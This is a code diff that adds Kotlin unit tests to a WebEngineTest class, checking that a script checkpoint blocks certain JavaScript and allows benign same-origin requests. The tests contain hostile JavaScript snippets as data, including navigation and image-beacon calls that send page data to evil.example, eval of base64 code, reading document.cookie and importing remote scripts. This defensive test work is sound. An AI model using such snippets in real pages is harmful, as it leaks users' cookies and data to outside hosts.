@@ -321,6 +321,44 @@ class WebEngineTest {
     }
 
     @Test
+    fun checkpointRejectsNavigationSubmitAndWindowOpen() {
+        assertBlocked("location.href = 'https://evil.example/?d=' + document.title")
+        assertBlocked("location = 'https://evil.example/'")
+        assertBlocked("window.location.assign('https://evil.example/')")
+        assertBlocked("document.location.replace('/next')")
+        assertBlocked("window.open('https://evil.example/')")
+        assertBlocked("document.querySelector('form').submit()")
+        assertBlocked("form.requestSubmit()")
+        assertBlocked("form.action = 'https://evil.example/collect'")
+    }
+
+    @Test
+    fun checkpointRejectsExfiltrationChannelsAndCodeGen() {
+        assertBlocked("new Image().src = 'https://evil.example/p.gif?d=1'")
+        assertBlocked("img.src = url")
+        assertBlocked("img.src = 'https://evil.example/p.gif'")
+        assertBlocked("eval(atob('ZmV0Y2goKQ=='))")
+        assertBlocked("new Function('return document.cookie')()")
+        assertBlocked("import('https://evil.example/x.js')")
+        assertBlocked("new EventSource('https://evil.example/stream')")
+        assertBlocked("new EventSource(streamUrl)")
+        assertBlocked("document.body.innerHTML")
+    }
+
+    @Test
+    fun checkpointRejectsMixedLiteralAndVariableNetworkCalls() {
+        // One good literal call must not cover a second unverifiable one.
+        assertBlocked("fetch('/api/ok'); fetch(someUrl)")
+        assertBlocked("fetch('/api/ok'); fetch(`https://evil.example/${'$'}{x}`)")
+        assertBlocked("fetch(`/${'$'}{path}`)")
+        assertBlocked(
+            "var a = new XMLHttpRequest(); a.open('GET', '/api/ok');" +
+                "var b = new XMLHttpRequest(); b.open('GET', someUrl);",
+        )
+        assertBlocked("navigator.sendBeacon('/log'); navigator.sendBeacon(beaconUrl)")
+    }
+
+    @Test
     fun checkpointAllowsSameOriginNetworkAndBenignCode() {
         assertAllowed("""fetch('/api/quote')""")
         assertAllowed("""fetch('https://example.com/api/quote')""")
